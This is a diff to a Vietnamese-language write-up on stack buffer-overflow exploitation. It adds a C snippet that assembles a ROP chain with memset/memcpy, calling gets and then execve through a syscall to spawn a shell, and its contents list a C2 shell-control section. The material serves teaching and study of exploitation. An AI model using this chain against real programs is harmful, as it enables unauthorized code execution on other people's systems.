@@ -22,7 +22,7 @@
   - [5.1 Tính và phân tích stack để soạn Gadget](#51-tính-và-phân-tích-stack-để-soạn-gadget)
   - [5.2 Gia công mã khai thác](#52-gia-công-mã-khai-thác)
     - [5.2.1 Soạn biến chứa địa chỉ Gadget](#521-soạn-biến-chứa-địa-chỉ-gadget)
-    - [5.2.2 Gửi địa chỉ qua memset và padding vào bộ đệm](#522-gửi-địa-chỉ-qua-memset-và-padding-vao-bo-dem)
+    - [5.2.2 Gửi địa chỉ qua `memcpy()`, `memset()` và padding vào bộ đệm](#522-gửi-địa-chỉ-qua-memcpy-memset-và-padding-vao-bo-dem)
     - 5.2.3 Đa tiến trình với `fork()` và `execl()`
     - 5.2.4 C2 điều khiển shell với 2D communicate
 - 6.Khai thác và kết quả
@@ -478,6 +478,38 @@ kết quả trong ảnh cho thấy `sub $0x50,%rsp` (`sub rsp, 0x50` dịch sang
 
 Vì vậy, phần này đã hoàn tất việc khởi tạo biến cục bộ gán các địa chỉ/Gadget vào theo các tên được đặt tương ứng với nó, tiếp theo chúng tôi sẽ tiến hành gửi các địa chỉ ấy lẫn giá trị cố định (làm đệm) lên ngăn xếp tại mục `5.2.2`.
 
-#### 5.2.2 Gửi địa chỉ qua memset và padding vào bộ đệm
+#### 5.2.2 Gửi địa chỉ qua `memcpy()`, `memset()` và padding vào bộ đệm
 
-Tiếp nối quy trình ở mục vừa rồi, phần này sẽ gửi dữ liệu trong các biến đã khởi tạo vào bộ đệm, mục đích chính khá đơn giản là tạo một chuỗi tải trọng có cấu trúc và chính xác để cung cấp từng mảnh đoạn vào các ô nhớ trong ngăn xếp.
+Tiếp nối quy trình ở mục vừa rồi, phần này sẽ gửi dữ liệu trong các biến đã khởi tạo vào bộ đệm, mục đích chính khá đơn giản là tạo một chuỗi tải trọng có cấu trúc và chính xác để cung cấp từng mảnh đoạn vào các ô nhớ trong ngăn xếp. Để làm được việc này, chúng tôi cần cân nhắc kỹ thứ tự sắp xếp của hàm `memset()` và `memcpy()`, do đã phân tích và soạn Gadget trên ngăn xếp dự đoán tại mục [5.1](#51-tính-và-phân-tích-stack-để-soạn-gadget) nên chúng tôi sẽ căn cứ vào đó cho việc này:
+
+```c
+	memset(buf,'A',offset); // padding để đến return address
+	memcpy(buf+offset, &ret , 8); // stack alignment
+	offset += 8;
+	memcpy(buf+offset,&pop_rdi, 8); // rdi lấy giá trị đỉnh stack -> pop rdi; ret
+	offset += 8;
+	memcpy(buf+offset, &rw_section, 8); // địa chỉ đến vùng nhớ tạm
+	offset += 8;
+	memcpy(buf+offset, &symbol_gets, 8); // gọi gets
+	offset += 8;
+	memcpy(buf+offset, &pop_rax, 8); // tiến hành chuỗi gọi shell
+	offset += 8;
+	memcpy(buf+offset, &syscall_number, 8); // cấp syscall number của execve vào rax
+	offset += 8;
+	memcpy(buf+offset, &pop_rdi, 8); // Phần này bắt đầu đưa địa chỉ của vùng nhớ tạm vào execve
+	offset += 8;
+	memcpy(buf+offset, &rw_section, 8);
+	offset += 8;
+	memcpy(buf+offset, &pop_rsi, 8); //phần này null
+	offset += 8;
+	memcpy(buf+offset, &tmp_zero, 8);
+	offset += 8;
+	memcpy(buf+offset, &pop_rdx, 8); // phần này null, nhưng sẽ có lệnh add rsp, 0x28
+	offset += 8;
+	memcpy(buf+offset, &tmp_zero, 8);
+	offset += 8;
+	memset(buf+offset, 'B', 0x28); // phần này padding để phản lại lệnh add rsp, 0x28
+	offset += 0x28;
+	memcpy(buf+offset, &system_call, 8); // gọi shell
+	offset += 8;
+```
